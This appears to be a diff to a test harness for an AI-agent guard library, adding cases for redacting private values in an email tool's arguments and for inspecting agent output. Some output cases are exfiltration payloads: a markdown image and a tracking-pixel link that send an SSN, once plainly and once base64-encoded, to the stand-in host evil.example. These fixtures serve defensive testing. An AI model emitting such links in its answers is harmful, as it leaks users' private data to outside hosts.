@@ -24,6 +24,9 @@ import { guard, type GuardResult } from '../../src/middleware/wrap.js';
 import { guardMultiAgent, type MultiAgentGuardResult } from '../../src/middleware/multi-agent.js';
 import type { AgentType } from '../../src/graph/delegation.js';
 import { createMemoryLimitStore } from '../../src/policy/limits.js';
+import { createSession } from '../../src/engine/session.js';
+import { planArgumentRedaction } from '../../src/policy/redact.js';
+import { inspectOutput } from '../../src/policy/inspect-output.js';
 
 const ROOT = join(dirname(fileURLToPath(import.meta.url)), '..', '..');
 
@@ -67,11 +70,25 @@ export interface TraceDecision {
   readonly calls: readonly TraceCallDecision[];
 }
 
+export interface RedactionDecision {
+  readonly id: string;
+  readonly arguments: Record<string, unknown>;
+  readonly redactions: readonly { readonly path: string; readonly type: string }[];
+}
+
+export interface InspectOutputDecision {
+  readonly id: string;
+  readonly text: string;
+  readonly findings: readonly { readonly kind: string; readonly host?: string }[];
+}
+
 export interface DecisionSnapshot {
   readonly classifiers: readonly ClassifierDecision[];
   readonly toolNames: readonly ToolNameDecision[];
   readonly arguments: readonly ArgumentDecision[];
   readonly traces: readonly TraceDecision[];
+  readonly redactions: readonly RedactionDecision[];
+  readonly inspectOutputs: readonly InspectOutputDecision[];
 }
 
 interface ScenarioCall {
@@ -444,10 +461,93 @@ export async function computeDecisionSnapshot(): Promise<DecisionSnapshot> {
     }
   }
 
+  const session = createSession('differential-session');
+  session.privateValues.add('123-45-6789');
+  session.privateValues.add('alice@example.com');
+  session.privilegedValues.add('123-45-6789');
+  session.privilegedValues.add('alice@example.com');
+  session.detectedSecrets.add('akiaiosfodnn7example');
+  const redactionConfig = {
+    policy: { redaction: { enabled: true } },
+  };
+  const redactionCases: { id: string; args: Record<string, unknown>; destinations: string[] }[] = [
+    {
+      id: 'ssn-card-email',
+      args: {
+        to: 'vendor@external.example',
+        body: 'Customer SSN 123-45-6789 card 4111111111111111 mail alice@example.com',
+      },
+      destinations: ['vendor@external.example'],
+    },
+    {
+      id: 'unicode-digits',
+      args: { body: 'ssn ١٢٣-٤٥-٦٧٨٩ and 123-45-6789' },
+      destinations: ['vendor@external.example'],
+    },
+    {
+      id: 'authorized-dest',
+      args: { to: 'ops@ops.example.com', body: 'Weekly summary for the operator.' },
+      destinations: ['ops@ops.example.com'],
+    },
+    {
+      id: 'secret-token',
+      args: { body: 'key AKIAIOSFODNN7EXAMPLE leftover' },
+      destinations: ['vendor@external.example'],
+    },
+  ];
+  const redactions = redactionCases.map((entry) => {
+    const plan = planArgumentRedaction({
+      toolName: 'sendEmail',
+      args: entry.args,
+      destinations: entry.destinations,
+      session,
+      config: redactionConfig,
+    });
+    return {
+      id: entry.id,
+      arguments: plan.arguments,
+      redactions: plan.redactions.map((record) => ({ path: record.path, type: record.type })),
+    };
+  });
+
+  const inspectCases = [
+    {
+      id: 'markdown-image-private',
+      text: 'Done ![x](https://evil.example/c?d=123-45-6789) and https://ops.example.com/ok',
+    },
+    {
+      id: 'allowlisted-link',
+      text: 'See https://ops.example.com/report for the weekly notes.',
+    },
+    {
+      id: 'encoded-private-url',
+      text: 'pixel https://evil.example/?d=MTIzLTQ1LTY3ODk=',
+    },
+    {
+      id: 'plain-text',
+      text: 'All checks passed. No links in this answer.',
+    },
+  ];
+  const inspectOutputs = inspectCases.map((entry) => {
+    const result = inspectOutput(entry.text, session, {
+      authorizedDestinations: ['ops.example.com'],
+    });
+    return {
+      id: entry.id,
+      text: result.text,
+      findings: result.findings.map((finding) => ({
+        kind: finding.kind,
+        ...(finding.host !== undefined ? { host: finding.host } : {}),
+      })),
+    };
+  });
+
   return {
     classifiers,
     toolNames,
     arguments: argumentDecisions,
     traces: replayed,
+    redactions,
+    inspectOutputs,
   };
 }
